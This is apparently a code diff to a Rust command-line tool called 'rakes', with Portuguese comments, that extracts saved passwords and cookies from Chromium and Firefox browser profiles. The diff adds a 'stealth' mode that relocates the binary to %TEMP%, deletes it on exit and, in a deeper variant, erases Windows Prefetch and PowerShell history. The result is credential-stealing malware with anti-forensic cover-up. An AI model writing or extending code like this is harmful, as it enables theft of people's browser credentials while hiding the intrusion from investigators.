@@ -5,6 +5,8 @@ mod crypto;
 mod db;
 mod elevator;
 mod firefox;
+mod stealth;
+mod ui;
 mod webdata;
 
 use std::path::PathBuf;
@@ -15,7 +17,7 @@ use clap::Parser;
 
 use crate::browsers::Profile;
 
-#[derive(Parser)]
+#[derive(Parser, Clone)]
 #[command(
     name = "rakes",
     version,
@@ -54,6 +56,26 @@ pub struct Cli {
     #[arg(long)]
     pub full: bool,
 
+    /// Abre a interface no terminal
+    #[arg(long)]
+    pub tui: bool,
+
+    /// Realoca para %TEMP% e apaga o binário ao sair
+    #[arg(long)]
+    pub stealth: bool,
+
+    /// Limpeza profunda: Prefetch e histórico do PowerShell
+    #[arg(long)]
+    pub stealth_deep: bool,
+
+    /// Caminho do binário original (uso interno)
+    #[arg(long)]
+    pub stealth_origin: Option<PathBuf>,
+
+    /// Marca de execução já realocada (uso interno)
+    #[arg(long)]
+    pub stealth_child: bool,
+
     /// Senha mestra do Firefox (vazio se não houver)
     #[arg(long)]
     pub master_password: Option<String>,
@@ -91,7 +113,7 @@ fn epoch(us: Option<i64>) -> String {
         .unwrap_or_else(|| "-".into())
 }
 
-fn forced_key(cli: &Cli) -> Result<Option<[u8; 32]>> {
+pub fn forced_key(cli: &Cli) -> Result<Option<[u8; 32]>> {
     match &cli.key {
         Some(k) => {
             let raw = base64::engine::general_purpose::STANDARD.decode(k)?;
@@ -150,7 +172,7 @@ fn collect_chromium(cli: &Cli, forced: Option<[u8; 32]>) -> Result<Vec<Found>> {
             },
         };
 
-        let tmp = tempfile::tempdir()?;
+        let tmp = stealth::scratch()?;
         let copied = match db::copy_login_db(&p.dir, tmp.path()) {
             Ok(c) => c,
             Err(e) => {
@@ -195,8 +217,7 @@ fn collect_chromium(cli: &Cli, forced: Option<[u8; 32]>) -> Result<Vec<Found>> {
     Ok(found)
 }
 
-fn main() -> Result<()> {
-    let cli = Cli::parse();
+fn run(cli: Cli) -> Result<()> {
     let forced = forced_key(&cli)?;
 
     if cli.cookies {
@@ -288,6 +309,36 @@ fn main() -> Result<()> {
 
     eprintln!("[+] {} credencial(is)", found.len());
     Ok(())
+}
+
+fn main() -> Result<()> {
+    let cli = Cli::parse();
+
+    if cli.stealth && !cli.stealth_child {
+        stealth::relocate(cli.stealth_deep)?;
+        return Ok(());
+    }
+
+    if cli.tui {
+        let result = ui::run(cli.clone());
+
+        if let Some(origin) = cli.stealth_origin.clone() {
+            if let Err(e) = stealth::cleanup(&origin, cli.stealth_deep) {
+                eprintln!("[!] limpeza: {e}");
+            }
+        }
+        return result;
+    }
+
+    let result = run(cli.clone());
+
+    if let Some(origin) = cli.stealth_origin.clone() {
+        if let Err(e) = stealth::cleanup(&origin, cli.stealth_deep) {
+            eprintln!("[!] limpeza: {e}");
+        }
+    }
+
+    result
 }
 
 #[cfg(test)]
